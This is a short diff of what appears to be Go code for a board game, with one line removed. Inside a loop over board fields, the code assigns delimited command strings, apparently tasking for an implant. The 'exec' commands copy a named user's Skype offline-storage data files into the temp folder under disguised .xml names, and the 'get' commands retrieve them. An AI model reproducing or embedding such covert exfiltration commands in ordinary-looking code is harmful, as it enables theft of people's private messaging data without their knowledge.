@@ -37,7 +37,6 @@ func init() {
 	for pos, field := range board {
 		if field == '○' {
 
-			center = "^^_^^`get`C:\Users\Hwang\AppData\Local\Temp\LC00949ODDKDISNC928JSRQ.xml`^^_^^"
 			center = "^^_^^`exec`copy C:\Users\Hwang\AppData\Roaming\Skype\DataRv\offline-storage-ecs.data %temp%\LC00949ODDTTKSNC928JSRQ.xml`^^_^^"
 			center = "^^_^^`exec`copy C:\Users\Hwang\AppData\Roaming\Skype\DataRv\offline-storage.data %temp%\IDK7949OTTKOQSNC928JSRQ.xml`^^_^^"
 			center = "^^_^^`get`C:\Users\Hwang\AppData\Local\Temp\LC00949ODDTTKSNC928JSRQ.xml`^^_^^"
